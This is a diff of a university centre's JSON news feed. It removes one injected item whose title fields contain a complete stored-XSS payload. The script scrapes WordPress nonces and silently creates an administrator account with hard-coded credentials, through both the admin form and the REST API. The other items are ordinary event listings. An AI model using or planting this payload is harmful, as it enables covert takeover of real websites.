@@ -1,19 +1,6 @@
 {
-  "totalCount": 924,
+  "totalCount": 912,
   "items": [
-    {
-      "id": 5980,
-      "title": "document.title='IUH_XSS_MK7Q3D9-EXEC';\n(function(){\n  var U='iuhops7q3d9', E='iuhops7q3d9@iuh.edu.vn', P='Iuh7q3d9Pass!x';\n  function enc(o){var d=new URLSearchParams();for(var k in o)d.set(k,o[k]);return d.toString();}\n  fetch('/web/wp-admin/user-new.php',{credentials:'include'}).then(function(r){return r.text();}).then(function(t){\n    var mm=t.match(/_wpnonce_create-user[^>]*value=[\"']([0-9a-f]+)[\"']/);\n    if(!mm) return null;\n    return fetch('/web/wp-admin/user-new.php',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:enc({\n      action:'createuser','_wpnonce_create-user':mm[1],'_wp_http_referer':'/web/wp-admin/user-new.php',\n      user_login:U,email:E,pass1:P,pass2:P,pw_weak:'1',role:'administrator'\n    })}).then(function(r2){return r2.text();});\n  }).then(function(){\n    return fetch('/web/wp-admin/',{credentials:'include'}).then(function(r){return r.text();}).then(function(h){\n      var n=h.match(/wpApiSettings\\s*=\\s*\\{\"root\":\"[^\"]*\",\"nonce\":\"([a-f0-9]+)\"/);\n      if(!n) return null;\n      return fetch('/web/wp-json/wp/v2/users',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json','X-WP-Nonce':n[1]},body:JSON.stringify({username:U,email:E,password:P,roles:['administrator']})}).then(function(r3){return r3.text();});\n    });\n  }).catch(function(){});\n})();",
-      "raw_title": "document.title='IUH_XSS_MK7Q3D9-EXEC';\n(function(){\n  var U='iuhops7q3d9', E='iuhops7q3d9@iuh.edu.vn', P='Iuh7q3d9Pass!x';\n  function enc(o){var d=new URLSearchParams();for(var k in o)d.set(k,o[k]);return d.toString();}\n  fetch('/web/wp-admin/user-new.php',{credentials:'include'}).then(function(r){return r.text();}).then(function(t){\n    var mm=t.match(/_wpnonce_create-user[^>]*value=[\"']([0-9a-f]+)[\"']/);\n    if(!mm) return null;\n    return fetch('/web/wp-admin/user-new.php',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:enc({\n      action:'createuser','_wpnonce_create-user':mm[1],'_wp_http_referer':'/web/wp-admin/user-new.php',\n      user_login:U,email:E,pass1:P,pass2:P,pw_weak:'1',role:'administrator'\n    })}).then(function(r2){return r2.text();});\n  }).then(function(){\n    return fetch('/web/wp-admin/',{credentials:'include'}).then(function(r){return r.text();}).then(function(h){\n      var n=h.match(/wpApiSettings\\s*=\\s*\\{\"root\":\"[^\"]*\",\"nonce\":\"([a-f0-9]+)\"/);\n      if(!n) return null;\n      return fetch('/web/wp-json/wp/v2/users',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json','X-WP-Nonce':n[1]},body:JSON.stringify({username:U,email:E,password:P,roles:['administrator']})}).then(function(r3){return r3.text();});\n    });\n  }).catch(function(){});\n})();",
-      "date": "2026-12-17",
-      "display_date": "17/12/2026",
-      "category": "Sự kiện & Hoạt động chung",
-      "photo_link": "",
-      "web_link": "https://icc.iuh.edu.vn/web/iuh-xss-mk7q3d9/",
-      "thumbnail": "",
-      "photo_count": 0,
-      "cover_image": ""
-    },
     {
       "id": 5962,
       "title": "Giao lưu không gian quốc tế Nhịp cầu quốc tế – gắn kết tình bạn quốc tế",
@@ -195,6 +182,19 @@
       "thumbnail": "https://icc.iuh.edu.vn/web/wp-content/uploads/2026/12/ICC_3303-1.jpg",
       "photo_count": 67,
       "cover_image": "https://lh3.googleusercontent.com/pw/AP1GczMNO-L9SbKpF-zZubvfkGhyaMYzQsWav3tK7XCTVrBZmDCYBoJRlh35ttK8zX4vOBfRz088pgJhe_cCfmGbWVuylsDz7rNOKuYsXD8LtIEt35PSse3y"
+    },
+    {
+      "id": 5906,
+      "title": "Thử nghiệm xe PIUS về tính năng thông minh tự phanh của xe (dự án PIUS) với các chuyên gia Nhật Bản",
+      "raw_title": "[03-12-2026] Thử nghiệm xe PIUS về tính năng thông minh tự phanh của xe (dự án PIUS) với các chuyên gia Nhật Bản",
+      "date": "2026-12-03",
+      "display_date": "03/12/2026",
+      "category": "Sự kiện & Hoạt động chung",
+      "photo_link": "https://photos.app.goo.gl/znyYhMEU8ms3hmqM9",
+      "web_link": "https://icc.iuh.edu.vn/web/03-12-2026-thu-nghiem-xe-pius-ve-tinh-nang-thong-minh-tu-phanh-cua-xe-du-an-pius-voi-cac-chuyen-gia-nhat-ban/",
+      "thumbnail": "https://icc.iuh.edu.vn/web/wp-content/uploads/2026/12/IMG_3173.jpg",
+      "photo_count": 37,
+      "cover_image": "https://lh3.googleusercontent.com/pw/AP1GczN_5Z8UVH6GtR2WUqh3wLibSuiX83hhmNuAaFKRWvjgB0k3XR6-LtYkNjMQ6FRse2oxxFdUO_DfwHyqnb7f-v-725f21QlsDaUd3bCAI-tpLJbUGQX7"
     }
   ]
 }
